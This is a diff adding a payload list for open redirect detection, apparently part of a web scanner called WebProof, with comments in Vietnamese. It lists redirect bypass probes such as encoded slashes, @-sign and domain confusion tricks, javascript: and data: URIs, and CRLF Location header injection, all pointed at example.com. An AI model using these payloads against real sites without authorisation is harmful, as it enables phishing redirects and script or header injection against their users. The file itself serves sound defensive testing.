@@ -1,0 +1,112 @@
+# Open Redirect Detection Probes — WebProof
+# Non-destructive. Probe dùng URL harmless (example.com) để detect redirect.
+#
+# Nguồn: OWASP WSTG-CLNT-04, PayloadsAllTheThings (MIT), HackTricks
+#
+# Detector kiểm tra xem response có redirect (3xx) đến external domain không.
+
+# ===================================================================
+# 1. BASIC REDIRECT URLs
+# ===================================================================
+http://example.com
+https://example.com
+http://example.com/
+https://example.com/
+//example.com
+//example.com/
+
+# ===================================================================
+# 2. PROTOCOL-RELATIVE BYPASS
+# ===================================================================
+///example.com
+////example.com
+/\example.com
+\/example.com
+
+# ===================================================================
+# 3. BACKSLASH BYPASS
+# ===================================================================
+\example.com
+\\example.com
+/\/example.com
+
+# ===================================================================
+# 4. AT-SIGN BYPASS (@)
+# ===================================================================
+http://target.com@example.com
+https://target.com@example.com
+//target.com@example.com
+http://target.com%40example.com
+
+# ===================================================================
+# 5. DOT BYPASS
+# ===================================================================
+http://example.com%2f%2f
+http://example.com/
+.example.com
+example.com
+
+# ===================================================================
+# 6. ENCODED VARIANTS
+# ===================================================================
+%68%74%74%70%3a%2f%2f%65%78%61%6d%70%6c%65%2e%63%6f%6d
+%2f%2fexample.com
+%2f%2f%65%78%61%6d%70%6c%65%2e%63%6f%6d
+%252f%252fexample.com
+%5cexample.com
+/%09/example.com
+/%0d/example.com
+
+# ===================================================================
+# 7. JAVASCRIPT PROTOCOL
+# ===================================================================
+javascript:alert(document.domain)//
+javascript://example.com/%0aalert(1)
+
+# ===================================================================
+# 8. DATA URI
+# ===================================================================
+data:text/html,<h1>redirect</h1>
+data:text/html;base64,PGgxPnJlZGlyZWN0PC9oMT4=
+
+# ===================================================================
+# 9. DOMAIN CONFUSION
+# ===================================================================
+http://example.com.target.com
+http://target.com.example.com
+http://exampleXcom
+http://example。com
+http://ⓔⓧⓐⓜⓟⓛⓔ.com
+
+# ===================================================================
+# 10. NULL BYTE
+# ===================================================================
+//example.com%00
+//example.com%00.target.com
+http://example.com%00.target.com
+
+# ===================================================================
+# 11. CRLF INJECTION (redirect context)
+# ===================================================================
+%0d%0aLocation: http://example.com
+%0aLocation: http://example.com
+%0d%0aLocation:%20http://example.com
+
+# ===================================================================
+# 12. PARAMETER POLLUTION
+# ===================================================================
+?url=http://example.com&url=http://target.com
+?redirect=http://example.com
+?next=http://example.com
+?return=http://example.com
+?goto=http://example.com
+?dest=http://example.com
+?destination=http://example.com
+?redir=http://example.com
+?redirect_url=http://example.com
+?redirect_uri=http://example.com
+?return_url=http://example.com
+?continue=http://example.com
+?forward=http://example.com
+?out=http://example.com
+?view=http://example.com
